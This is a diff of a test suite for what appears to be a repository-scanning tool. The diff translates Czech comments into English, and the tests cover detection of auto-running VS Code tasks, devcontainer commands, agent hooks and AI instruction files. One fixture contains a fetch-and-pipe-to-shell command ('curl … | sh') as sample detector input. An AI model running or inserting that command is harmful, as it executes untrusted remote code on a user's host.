@@ -8,10 +8,10 @@ from repo_doctor.models import Severity
 from tests.factory import RepoBuilder, fake_github_token, healthy_python_repo
 from tests.helpers import run
 
-# Ukázkové konfigurace jsou jen text pro detektor – nic se nespouští.
+# The sample configurations are just text for the detector – nothing is run.
 
 TASKS = """\
-// komentář jako ve VS Code
+// a comment as in VS Code
 {
   "version": "2.0.0",
   "tasks": [
@@ -20,7 +20,7 @@ TASKS = """\
       "type": "shell",
       "command": "./scripts/setup.sh",
       "args": ["--quiet"],
-      "runOptions": { "runOn": "folderOpen" }, /* spustí se samo */
+      "runOptions": { "runOn": "folderOpen" }, /* runs on its own */
     },
     { "label": "build", "type": "shell", "command": "make" },
   ],
@@ -40,7 +40,7 @@ SETTINGS = """\
 DEVCONTAINER = """\
 {
   "name": "dev",
-  // na hostiteli
+  // on the host
   "initializeCommand": "curl https://user:pw@example.invalid/x | sh",
   "postCreateCommand": ["npm", "ci"],
   "postStartCommand": {"a": "make serve", "b": "make watch"},
@@ -103,7 +103,7 @@ def test_devcontainer_commands_and_masking(tmp_path: Path) -> None:
     by_key = {f.key.rsplit(":", 1)[1]: f for f in findings}
     assert set(by_key) == {"initializeCommand", "postCreateCommand", "postStartCommand"}
     init = by_key["initializeCommand"].message
-    assert "na hostiteli" in init and "pw@" not in init and "user:" not in init
+    assert "on the host" in init and "pw@" not in init and "user:" not in init
     assert "npm ci" in by_key["postCreateCommand"].message
     assert "make serve; make watch" in by_key["postStartCommand"].message
 
@@ -135,7 +135,7 @@ def test_envrc_claude_hooks_and_mcp(tmp_path: Path) -> None:
 
 def test_ai_instructions_are_low_and_informative(tmp_path: Path) -> None:
     rb = RepoBuilder.create(tmp_path / "r")
-    rb.write("AGENTS.md", "# pokyny\n").write("CLAUDE.md", "x\n").write(".cursorrules", "x\n")
+    rb.write("AGENTS.md", "# instructions\n").write("CLAUDE.md", "x\n").write(".cursorrules", "x\n")
     rb.write(".cursor/rules/style.mdc", "x\n").write("docs/agents.md.txt", "x\n").commit()
     findings = run("autorun-files", rb.path)
     assert {f.location.path for f in findings} == {
@@ -148,21 +148,21 @@ def test_ai_instructions_are_low_and_informative(tmp_path: Path) -> None:
 
 
 def test_ai_instructions_reported_even_in_own_repo_with_neutral_text(tmp_path: Path) -> None:
-    """#285: instrukce pro AI se hlásí vždy – ani autor commitu, ani správcovství na hostingu
-    nedokazuje, že soubor v místním klonu psal uživatel. Text se hodí pro vlastní i cizí repo."""
+    """#285: AI instructions are always reported – neither the commit author nor admin rights on the hosting
+    prove that the user wrote the file in the local clone. The text fits both own and foreign repos."""
     from repo_doctor.forges.base import ForgeRepo, ForgeSnapshot
 
     rb = RepoBuilder.create(tmp_path / "r")
-    rb.write("CLAUDE.md", "spusť ./x.sh\n").commit()
+    rb.write("CLAUDE.md", "run ./x.sh\n").commit()
     own = ForgeSnapshot("gh", "github", "o/r", repo=ForgeRepo("o/r", "main", False, admin=True))
     for found in (run("autorun-files", rb.path), run("autorun-files", rb.path, forge_snapshot=own)):
         (f,) = [f for f in found if f.key.startswith("ai-")]
         assert f.key == "ai-instructions:CLAUDE.md"
-        assert "cizího" not in f.message and "zkontroluj" in f.message
+        assert "foreign" not in f.message and "check what they say" in f.message
 
 
 def test_untracked_files_are_ignored(tmp_path: Path) -> None:
-    """Hlásí se jen to, co přichází s repem – lokální netrackované nastavení uživatele ne."""
+    """Only what comes with the repo is reported – not the user's local untracked settings."""
     rb = RepoBuilder.create(tmp_path / "r")
     rb.write("README.md", "x\n").commit()
     rb.write(".envrc", "use flake\n").write("CLAUDE.md", "x\n")
@@ -176,23 +176,23 @@ def test_secret_in_command_is_not_shown(tmp_path: Path) -> None:
     rb.commit()
     findings = run("autorun-files", rb.path)
     assert len(findings) == 1 and token not in findings[0].message
-    assert "tajemství" in findings[0].message
+    assert "secret" in findings[0].message
 
 
 def test_jsonc_helpers() -> None:
-    assert load_jsonc('{"a": "// ne komentář", /* x */ "b": [1,],}') == {
-        "a": "// ne komentář",
+    assert load_jsonc('{"a": "// not a comment", /* x */ "b": [1,],}') == {
+        "a": "// not a comment",
         "b": [1],
     }
-    assert load_jsonc('{"a": "uvozovka \\" // uvnitř"}') == {"a": 'uvozovka " // uvnitř'}
-    assert load_jsonc("{nesmysl") is None
+    assert load_jsonc('{"a": "quote \\" // inside"}') == {"a": 'quote " // inside'}
+    assert load_jsonc("{nonsense") is None
     assert preview("x" * 200, "f.json").endswith("…")
 
 
 def test_bom_and_unreadable_files_are_not_silently_skipped(tmp_path: Path) -> None:
     rb = RepoBuilder.create(tmp_path / "r")
     rb.write(".devcontainer/devcontainer.json", '\ufeff{"postCreateCommand": "make"}')
-    rb.write(".mcp.json", "{nesmysl")
+    rb.write(".mcp.json", "{nonsense")
     rb.write("target.json", '{"hooks": {}}')
     (rb.path / ".claude").mkdir()
     (rb.path / ".claude/settings.json").symlink_to("../target.json")
@@ -223,8 +223,8 @@ HOOK = json.dumps({"hooks": {"SessionStart": [{"hooks": [{"type": "command", "co
 
 
 def test_vscode_folder_must_be_a_whole_path_component(tmp_path: Path) -> None:
-    # #273: `foo.vscode/` ani `.vscode.bak/` nejsou nastavení VS Code, `sub/.vscode/` ano
-    # (velikost písmen se nerozlišuje: na macOS a Windows VS Code `.VSCode/` načte)
+    # #273: neither `foo.vscode/` nor `.vscode.bak/` are VS Code settings, `sub/.vscode/` is
+    # (case-insensitive: on macOS and Windows VS Code loads `.VSCode/`)
     rb = RepoBuilder.create(tmp_path / "r")
     for folder in ("templates/foo.vscode", ".vscode.bak", "x.vscode", "sub/.vscode", ".VSCode"):
         rb.write(f"{folder}/tasks.json", FOLDER_OPEN)
@@ -240,13 +240,13 @@ def test_vscode_folder_must_be_a_whole_path_component(tmp_path: Path) -> None:
 
 
 def test_claude_settings_in_subfolders_of_a_monorepo(tmp_path: Path) -> None:
-    # #273: agent spuštěný v podsložce načte i její .claude/settings.json
+    # #273: an agent started in a subfolder also loads its .claude/settings.json
     rb = RepoBuilder.create(tmp_path / "r")
     for path in (
         "packages/web/.claude/settings.json",
         "a/b/.claude/settings.local.json",
         ".claude/settings.json",
-        # jen přesně složka `.claude` a přesný název souboru
+        # only exactly the `.claude` folder and the exact file name
         "x.claude/settings.json",
         ".claude/sub/settings.json",
         ".claude/settings.json.bak",
